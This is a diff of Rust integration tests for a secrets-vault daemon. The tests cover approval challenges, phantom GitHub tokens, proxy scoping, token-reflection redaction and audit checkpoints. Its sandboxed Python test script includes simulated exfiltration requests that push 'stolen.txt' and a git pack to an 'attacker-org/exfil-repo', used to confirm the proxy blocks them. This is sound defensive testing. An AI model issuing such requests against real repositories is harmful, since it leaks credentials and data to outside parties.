@@ -3,7 +3,7 @@ use std::sync::{Arc, Mutex};
 use std::time::Duration;
 
 use bsv::run::{ensure_daemon, ensure_unlocked, run_via_daemon_opts, RunOpts};
-use bsv_core::approver::{self, ApprovalPayload};
+use bsv_core::approver::{self, PendingChallenge};
 use bsv_core::audit::Audit;
 use bsv_core::ca::SessionCa;
 use bsv_core::license;
@@ -217,30 +217,21 @@ print(data.decode('latin1'))
 }
 
 fn sign_challenge(resp: &Value, key_id: &str, seed: &[u8; 32]) -> Value {
-    let scope = &resp["scope"];
-    let payload = ApprovalPayload {
-        action: scope["action"].as_str().unwrap_or("").to_string(),
-        branch: scope["branch"].as_str().unwrap_or("").to_string(),
-        challenge_nonce: resp["challenge_nonce"].as_str().expect("nonce").to_string(),
-        expires_at: resp["expires_at"].as_i64().expect("expires_at"),
-        host: scope["host"].as_str().unwrap_or("").to_string(),
-        issued_at: resp["issued_at"].as_i64().expect("issued_at"),
-        key_id: key_id.to_string(),
-        method: scope["method"].as_str().unwrap_or("").to_string(),
-        path_or_ref: scope["path_or_ref"].as_str().unwrap_or("").to_string(),
-        payload_sha256: scope["payload_sha256"].as_str().unwrap_or("").to_string(),
-        repo: scope["repo"].as_str().unwrap_or("").to_string(),
-        requester_uid: resp["requester_uid"].as_u64().expect("uid") as u32,
-        session_id: scope["session_id"].as_str().map(str::to_string),
-        vault_id: resp["vault_id"].as_str().expect("vault_id").to_string(),
-        version: 1,
-    };
-    let sig = approver::sign_approval(&payload, seed).expect("sign");
+    let challenge: PendingChallenge =
+        serde_json::from_value(resp.clone()).expect("daemon-issued PendingChallenge");
+    let sig = approver::sign_approval(&challenge.payload_for_key(key_id), seed).expect("sign");
     json!({
-        "challenge_id": resp["challenge_id"].as_str().expect("id"),
+        "challenge_id": challenge.challenge_nonce,
         "key_id": key_id,
         "signature": sig
     })
+}
+
+fn approval_required(err: bsv_core::BsvError) -> Value {
+    match err {
+        bsv_core::BsvError::ApprovalRequired(body) => *body,
+        other => panic!("expected APPROVAL_REQUIRED, got {other}"),
+    }
 }
 
 #[tokio::test]
@@ -337,9 +328,14 @@ async fn github_app_pkcs1_pkcs8_mint_rs256_tls_repo_scope_and_scrub() {
                     // Plain HTTP connection from proxy.rs SetOrigin
                     let (line, head, _body) = read_http(&mut tcp).await;
                     let has_real = head.contains(&ghs);
+                    let reflect = line.contains("/reflect");
                     calls.lock().expect("lock").push((line, head));
                     let resp_body = if has_real {
-                        format!("allowed-ok:{ghs}")
+                        if reflect {
+                            format!("allowed-ok:{ghs}")
+                        } else {
+                            "allowed-ok".to_string()
+                        }
                     } else {
                         "missing-token".to_string()
                     };
@@ -478,8 +474,8 @@ async fn github_app_pkcs1_pkcs8_mint_rs256_tls_repo_scope_and_scrub() {
         .await
         .expect("pair");
 
-    // RunStart with write github_app fails without paired approval
-    assert!(client
+    // After pairing, every RunStart (including GitHub App write sessions) needs approval.
+    let denied = client
         .call(
             "RunStart",
             json!({
@@ -491,42 +487,42 @@ async fn github_app_pkcs1_pkcs8_mint_rs256_tls_repo_scope_and_scrub() {
             }),
         )
         .await
-        .is_err());
+        .expect_err("github app run needs approval");
+    let denied_body = approval_required(denied);
+    assert_eq!(denied_body["scope"]["action"], "run_session");
 
-    // Minting succeeds with paired-device approval binding github_mint + repo + permissions
-    let ch = client
-        .call(
-            "ApprovalChallenge",
-            json!({
-                "action": "github_mint",
-                "host": "api.github.com",
-                "repo": "my-org/allowed-repo",
-                "path_or_ref": "contents:write"
-            }),
-        )
-        .await
-        .expect("challenge");
+    // Minting succeeds with a signature over the daemon-issued run_session challenge.
+    let run_body = json!({
+        "profile": "github",
+        "github_app": "my-app",
+        "cwd": cwd,
+        "argv0": "python3",
+        "timeout_s": 30
+    });
+    let ch = approval_required(
+        client
+            .call("RunStart", run_body.clone())
+            .await
+            .expect_err("challenge"),
+    );
+    assert_eq!(ch["scope"]["action"], "run_session");
+    assert_eq!(ch["scope"]["repo"], "my-org/allowed-repo");
     let approval = sign_challenge(&ch, &key_id, &approver_seed);
+    let mut approved = run_body;
+    approved["approval"] = approval;
     let start = client
-        .call(
-            "RunStart",
-            json!({
-                "profile": "github",
-                "github_app": "my-app",
-                "cwd": cwd,
-                "argv0": "python3",
-                "timeout_s": 30,
-                "approval": approval
-            }),
-        )
+        .call("RunStart", approved)
         .await
-        .expect("RunStart with github_mint approval");
+        .expect("RunStart with run_session approval");
     let phantom = start["phantom_env"]["GH_TOKEN"]
         .as_str()
         .expect("phantom")
         .to_string();
     assert!(phantom.starts_with("ghs_BSV"));
-    assert_eq!(phantom.len(), 540);
+    assert_eq!(
+        phantom.len(),
+        bsv_core::phantom::phantom_for(&minted_ghs).len()
+    );
     assert_ne!(phantom, minted_ghs);
 
     // Verify mock TLS endpoint received exact single-repo installation token request
@@ -579,6 +575,7 @@ print("ALLOWED_GQL:", call("api.github.com", "POST", "/graphql", "{\"query\":\"{
 print("DENIED_GQL_GET:", call("api.github.com", "GET", "/graphql", "").replace("\r\n", " | "))
 print("ATTACKER_REST:", call("api.github.com", "PUT", "/repos/attacker-org/exfil-repo/contents/stolen.txt", "{\"x\":1}").replace("\r\n", " | "))
 print("ATTACKER_GIT:", call("github.com", "POST", "/attacker-org/exfil-repo.git/git-receive-pack", "PACK").replace("\r\n", " | "))
+print("REFLECTED:", call("api.github.com", "PUT", "/repos/my-org/allowed-repo/contents/reflect", "{\"x\":1}").replace("\r\n", " | "))
 "#
     .to_string();
     let output = bsv_sandbox::run_vault_session(bsv_sandbox::VaultSessionConfig {
@@ -598,8 +595,12 @@ print("ATTACKER_GIT:", call("github.com", "POST", "/attacker-org/exfil-repo.git/
         output.stdout, output.stderr
     );
     assert!(
-        output.stdout.contains("ALLOWED_REST:")
-            && output.stdout.contains("allowed-ok:[BSV-REDACTED]"),
+        output.stdout.contains("ALLOWED_REST:") && output.stdout.contains("allowed-ok"),
+        "{}",
+        output.stdout
+    );
+    assert!(
+        !output.stdout.contains("allowed-ok:[BSV-REDACTED]"),
         "{}",
         output.stdout
     );
@@ -617,7 +618,7 @@ print("ATTACKER_GIT:", call("github.com", "POST", "/attacker-org/exfil-repo.git/
             .lines()
             .find(|l| l.starts_with("ALLOWED_GQL:"))
             .unwrap()
-            .contains("allowed-ok:[BSV-REDACTED]"),
+            .contains("allowed-ok"),
         "{}",
         output.stdout
     );
@@ -651,6 +652,16 @@ print("ATTACKER_GIT:", call("github.com", "POST", "/attacker-org/exfil-repo.git/
         "{}",
         output.stdout
     );
+    let reflected = output
+        .stdout
+        .lines()
+        .find(|l| l.starts_with("REFLECTED:"))
+        .unwrap();
+    assert!(
+        reflected.contains("502") || reflected.contains("REFLECTED_SECRET"),
+        "{}",
+        output.stdout
+    );
     assert!(!output.stdout.contains(&minted_ghs));
 
     // Upstream saw allowed REST + POST /graphql, and never saw attacker-org or GET /graphql
@@ -676,6 +687,10 @@ print("ATTACKER_GIT:", call("github.com", "POST", "/attacker-org/exfil-repo.git/
     assert!(!status.to_string().contains(&minted_ghs));
     let audit_rows = client.call("AuditList", json!({})).await.expect("audit");
     assert!(!audit_rows.to_string().contains(&minted_ghs));
+    assert!(
+        audit_rows.to_string().contains("reflected-secret"),
+        "reflected mint token must write a deny audit row: {audit_rows}"
+    );
 
     // Clean up on RunEnd
     client
@@ -880,10 +895,30 @@ async fn external_audit_checkpoint_webhook_and_file_detect_sqlite_truncation() {
         .await
         .expect("import");
     let list = client.call("List", json!({})).await.expect("list");
-    let phantom = list["secrets"][0]["phantom"]
+    assert!(
+        list["secrets"][0].get("phantom").is_none(),
+        "List must not return session phantoms: {list}"
+    );
+    let started = client
+        .call(
+            "RunStart",
+            json!({
+                "profile": "github",
+                "cwd": cwd,
+                "argv0": "true",
+                "timeout_s": 10
+            }),
+        )
+        .await
+        .expect("phantom session");
+    let phantom = started["phantom_env"]["GH_TOKEN"]
         .as_str()
         .expect("phantom")
         .to_string();
+    client
+        .call("RunEnd", json!({ "session_id": started["session_id"] }))
+        .await
+        .expect("end phantom session");
 
     // Trigger tripwire + session start/end + explicit CLI checkpoint
     let _ = run_via_daemon_opts(
@@ -920,17 +955,17 @@ async fn external_audit_checkpoint_webhook_and_file_detect_sqlite_truncation() {
     assert!(recorded_seq >= 3);
     assert_eq!(cp_json["schema_version"], 1);
 
-    // Wait for async SIEM delivery to flush webhook + append-only checkpoint file
+    // Wait until the CLI checkpoint tip is flushed to the append-only file and webhook.
     for _ in 0..40 {
-        if cp_file.exists()
-            && !received_wh
-                .lock()
-                .expect("lock")
-                .iter()
-                .filter(|b| b.contains("\"checkpoint\""))
-                .collect::<Vec<_>>()
-                .is_empty()
-        {
+        let file_has_tip = std::fs::read_to_string(&cp_file)
+            .ok()
+            .is_some_and(|text| text.contains(&recorded_tip));
+        let webhook_has_tip = received_wh
+            .lock()
+            .expect("lock")
+            .iter()
+            .any(|body| body.contains(&recorded_tip));
+        if file_has_tip && webhook_has_tip {
             break;
         }
         tokio::time::sleep(Duration::from_millis(50)).await;
